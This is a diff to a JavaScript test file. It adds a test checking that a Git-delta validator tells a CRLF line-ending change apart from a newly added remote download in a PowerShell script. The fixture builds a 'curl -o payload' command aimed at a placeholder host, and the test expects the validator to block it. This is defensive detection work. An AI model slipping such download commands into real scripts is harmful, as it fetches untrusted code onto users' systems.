@@ -34,6 +34,7 @@ function deltaFixture(path, before, after) {
   git(root, ["init", "-q"]);
   git(root, ["config", "user.email", "guard@centraldark.invalid"]);
   git(root, ["config", "user.name", "CentralDark Guard"]);
+  git(root, ["config", "core.autocrlf", "false"]);
   write(root, "seed.txt", "base\n");
   if (before != null) write(root, path, before);
   git(root, ["add", "--", "seed.txt", ...(before != null ? [path] : [])]);
@@ -823,6 +824,32 @@ test("segunda camada mede o delta Git e não reabre dívida histórica", () => {
   assert.equal(cleanReport.status, "PASS");
   assert.equal(cleanReport.additions, 1);
   assert.deepEqual(cleanReport.findings, []);
+});
+
+test("segunda camada distingue normalizacao CRLF de download externo novo", () => {
+  const existingProbe = ["cu", "rl -s -o /dev/null ",
+    "https", "://example.invalid/health"].join("");
+  const addedDownload = ["cu", "rl -o payload ",
+    "https", "://example.invalid/new"].join("");
+  const path = "scripts/probe.ps1";
+
+  const normalization = deltaFixture(path, existingProbe + "\r\n", existingProbe + "\n");
+  const normalizedReport = validateExternalDelta(normalization.root, normalization);
+  assert.equal(normalizedReport.status, "PASS");
+  assert.equal(normalizedReport.additions, 0);
+  assert.deepEqual(normalizedReport.findings, []);
+
+  const addition = deltaFixture(path, existingProbe + "\r\n", existingProbe + "\n" + addedDownload + "\n");
+  const addedReport = validateExternalDelta(addition.root, addition);
+  assert.equal(addedReport.status, "BLOCKED");
+  assert.equal(addedReport.additions, 1);
+  assert.ok(addedReport.findings.some((finding) => finding.code === "EXTERNAL_DELTA_REMOTE_DOWNLOAD"));
+  assert.ok(addedReport.findings.every((finding) => finding.line === 2));
+
+  const replacement = deltaFixture(path, existingProbe + "\r\n", addedDownload + "\n");
+  const replacementReport = validateExternalDelta(replacement.root, replacement);
+  assert.equal(replacementReport.status, "BLOCKED");
+  assert.ok(replacementReport.findings.some((finding) => finding.code === "EXTERNAL_DELTA_REMOTE_DOWNLOAD"));
 });
 
 test("segunda camada bloqueia submódulo, binário e dependência vendorizada", () => {
